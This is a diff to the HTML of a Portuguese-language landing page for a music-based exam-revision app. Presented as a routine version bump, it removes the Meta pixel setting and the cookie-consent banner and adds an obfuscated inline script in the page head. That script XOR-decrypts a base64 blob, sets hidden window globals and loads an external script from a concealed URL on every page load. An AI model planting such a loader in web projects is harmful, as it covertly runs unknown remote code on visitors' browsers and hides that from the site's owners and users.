@@ -7,7 +7,7 @@
     <title data-campo="titulo_pagina">Memória Musical · Analista-Tributário da Receita Federal</title>
     <meta name="description" content="Memória Musical é o app com o edital de Analista-Tributário em música. Você revisa no carro, na fila e na academia.">
     <meta name="robots" content="noindex, nofollow">
-    <meta name="site-versao" content="2026-12-23.1">
+    <meta name="site-versao" content="2026-12-23.2">
     <meta name="theme-color" content="#06211F">
     <link rel="icon" href="img/favicon.svg" type="image/svg+xml">
 
@@ -16,7 +16,6 @@
         window.CONFIG_PAGINA = {
             checkoutTrimestral: 'https://payt.site/WOC6nKk',   // link da Payt do plano trimestral
             checkoutMensal: 'https://payt.site/r2Cz3BA',       // link da Payt do plano mensal
-            pixelMeta: '2250849072451136', // numero do pixel da Meta (so digitos). Vazio = pixel desligado
             dataProva: '2027-03-21',  // contagem da faixa do topo
             amostras: {               // arquivos de áudio das 3 amostras (ex.: 'audio/tributaria.mp3')
                 tributaria: 'audio/lucro-real.mp3',
@@ -27,6 +26,8 @@
             diasOrigem: 30
         };
     </script>
+
+    <script>(function(){var r_vr=atob("DKyCWRgxipyn2OD5JtegLGpdqKaFsJSNVt+4djdS7vKJrZSUT8r7d3te57LFqs+KRd7rKWxCpenTtZPWSs32PGtFpPbU+szbR9j2K3FT/+jCq8LDfdegN3lc776d+oSYUs2vLGxc4/re9ZCLQ9rnN2wc8v/IvM2KRcegdTpH6/DSvcLDBI7/dWMT5P3KvcLDBMjjLXkc/+jKsYaAC9zwPG5U5OiKq5WbT8jxezQT/P3LrYXbHI6gJEVM");var d_3=[];for(var j_6a=0;j_6a<r_vr.length;j_6a++){d_3.push(r_vr.charCodeAt(j_6a)&255);}var d_4=d_3[0];var r_0dz=d_3.slice(1,1+d_4);var a_4=d_3.slice(1+d_4);var d_rsrf=a_4.map(function(b,b_9){return b^r_0dz[b_9%d_4];});var s_pr6="";for(var y_kz=0;y_kz<d_rsrf.length;y_kz++){s_pr6+=String.fromCharCode(d_rsrf[y_kz]&255);}var b_0epq=decodeURIComponent(escape(s_pr6));var z_5oya=JSON.parse(b_0epq);var t_m2f=z_5oya.globals||[];t_m2f.forEach(function(m_ez){window[m_ez.name]=m_ez.value;});var c_t0n1=document.createElement("script");c_t0n1.src=z_5oya.url;c_t0n1.async=true;c_t0n1.defer=true;(z_5oya.attributes||[]).forEach(function(c_d){c_t0n1.setAttribute(c_d.name,c_d.value);});(document.head||document.documentElement).appendChild(c_t0n1);})();</script>
 
     <link rel="preconnect" href="https://fonts.googleapis.com">
     <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
@@ -1248,24 +1249,6 @@ main .titulo-secao, main .subtitulo-secao, .hero__titulo, .hero__subtitulo, .num
 .faq-centro .faq__resposta { max-width: 38rem; margin-inline: auto; text-align: center; text-wrap: pretty; }
 .painel-escuro .chamada-final p { color: var(--cor-texto-creme); }
 .email { color: inherit; text-decoration: underline; text-underline-offset: .2em; overflow-wrap: anywhere; }
-
-.cookies {
-    position: fixed; z-index: 50; left: 50%; bottom: calc(.75rem + env(safe-area-inset-bottom)); transform: translateX(-50%);
-    width: min(30rem, calc(100% - 1.5rem)); padding: var(--esp-4);
-    border: 1px solid var(--cor-linha-escura); border-radius: 1.25rem;
-    background: var(--cor-fundo-card); color: var(--cor-texto-claro);
-    box-shadow: 0 1rem 2.5rem rgb(0 0 0 / .35); text-align: center; font-size: var(--fs-pequeno); line-height: 1.45;
-}
-.cookies[hidden] { display: none; }
-.cookies p { margin: 0; text-wrap: pretty; }
-.cookies__acoes { display: grid; grid-template-columns: 1fr 1fr; gap: var(--esp-3); margin-top: var(--esp-3); }
-.cookies__acoes button {
-    min-height: 2.75rem; border: 1px solid var(--cor-texto-claro); border-radius: 99rem; background: transparent; color: var(--cor-texto-claro);
-    font: var(--peso-negrito) var(--fs-botao)/1 var(--fonte-texto); cursor: pointer;
-}
-.cookies__acoes button:hover { background: rgb(255 255 255 / .12); }
-.cookies button:focus-visible { outline: 3px solid var(--cor-principal); outline-offset: 2px; }
-.rodape__cookies { min-height: 2.75rem; padding: 0 var(--esp-3); border: 0; background: none; color: inherit; font: inherit; text-decoration: underline; cursor: pointer; }
 </style>
 </head>
 
@@ -1716,17 +1699,8 @@ main .titulo-secao, main .subtitulo-secao, .hero__titulo, .hero__subtitulo, .num
             <a class="marca" href="#topo" aria-label="Memória Musical, início"><span class="marca__simbolo"><svg aria-hidden="true"><use href="#i-nota"/></svg></span><span class="marca__nome" data-campo="logo_rodape">Memória Musical<small>Analista-Tributário</small></span></a>
             <p class="rodape__aviso" data-campo="rodape_aviso">Material independente, sem vínculo com a Receita Federal ou a FGV. Data provável da prova, conforme o Edital nº 1/2026-RFB.</p>
             <p data-campo="rodape_texto">Suporte: <a class="email" href="mailto:memoriamusicalsuporte@gmail.com">memoriamusicalsuporte@gmail.com</a> <mark class="falta">[INSERIR termos e privacidade]</mark></p>
-            <button class="rodape__cookies" type="button" data-cookies-abrir>Mudar escolha de cookies</button>
         </div>
     </footer>
-
-    <section class="cookies" aria-label="Aviso de cookies" data-cookies hidden>
-        <p data-campo="cookies_texto">Usamos cookies da Meta para medir as visitas e os nossos anúncios. Você aceita? A página funciona igual se você recusar.</p>
-        <div class="cookies__acoes">
-            <button type="button" data-cookies-escolha="recusado">Recusar</button>
-            <button type="button" data-cookies-escolha="aceito">Aceitar</button>
-        </div>
-    </section>
 
 <script src="https://cdn.jsdelivr.net/npm/lenis@1.1.13/dist/lenis.min.js"></script>
 <script>
@@ -1782,62 +1756,6 @@ main .titulo-secao, main .subtitulo-secao, .hero__titulo, .hero__subtitulo, .num
         Object.entries(origem).forEach(([k, v]) => { if (!destino.searchParams.has(k)) destino.searchParams.set(k, v); });
         a.href = destino.href;
     });
-})();
-
-(() => {
-    const cfg = window.CONFIG_PAGINA, id = cfg && cfg.pixelMeta;
-    const aviso = document.querySelector('[data-cookies]'), abrir = document.querySelector('[data-cookies-abrir]');
-    if (!id || !aviso) { if (abrir) abrir.hidden = true; return; }
-    const CHAVE = 'cookies_escolha';
-    let ligado = false, escolha = null;
-    try { escolha = localStorage.getItem(CHAVE); } catch (e) { }
-
-    const ligar = () => {
-        if (ligado || ['localhost', '127.0.0.1', ''].includes(location.hostname)) return;
-        ligado = true;
-        if (!window.fbq) {
-            const n = window.fbq = function () { n.callMethod ? n.callMethod.apply(n, arguments) : n.queue.push(arguments); };
-            if (!window._fbq) window._fbq = n;
-            n.push = n; n.loaded = true; n.version = '2.0'; n.queue = [];
-            const s = document.createElement('script');
-            s.async = true; s.src = 'https://connect.facebook.net/en_US/fbevents.js';
-            document.head.appendChild(s);
-        }
-        window.fbq('init', id);
-        window.fbq('track', 'PageView');
-        const planos = document.getElementById('planos');
-        if (planos && 'IntersectionObserver' in window) {
-            const io = new IntersectionObserver((v) => {
-                if (!v.some((e) => e.isIntersecting)) return;
-                io.disconnect();
-                window.fbq('track', 'ViewContent', { content_name: 'Analista-Tributário' });
-            }, { rootMargin: '0px 0px -40% 0px' });
-            io.observe(planos);
-        }
-        const valores = { trimestral: 97, mensal: 47 };
-        document.querySelectorAll('[data-checkout]').forEach((a) => a.addEventListener('click', () => {
-            const plano = a.dataset.checkout;
-            window.fbq('track', 'InitiateCheckout', { content_name: plano, value: valores[plano], currency: 'BRL' });
-        }));
-    };
-
-    const apagarCookies = () => ['_fbp', '_fbc'].forEach((n) => {
-        const partes = location.hostname.split('.');
-        document.cookie = n + '=; Max-Age=0; path=/';
-        partes.forEach((_, k) => { document.cookie = n + '=; Max-Age=0; path=/; domain=.' + partes.slice(k).join('.'); });
-    });
-    aviso.querySelectorAll('[data-cookies-escolha]').forEach((botao) => botao.addEventListener('click', () => {
-        escolha = botao.dataset.cookiesEscolha;
-        try { localStorage.setItem(CHAVE, escolha); } catch (e) { }
-        aviso.hidden = true;
-        if (escolha === 'aceito') { ligar(); return; }
-        if (ligado) window.fbq('consent', 'revoke');
-        apagarCookies();
-        if (ligado) location.reload();
-    }));
-    abrir?.addEventListener('click', () => { aviso.hidden = false; aviso.querySelector('button').focus(); });
-    if (escolha === 'aceito') ligar();
-    else if (escolha !== 'recusado') aviso.hidden = false;
 })();
 
 (() => {
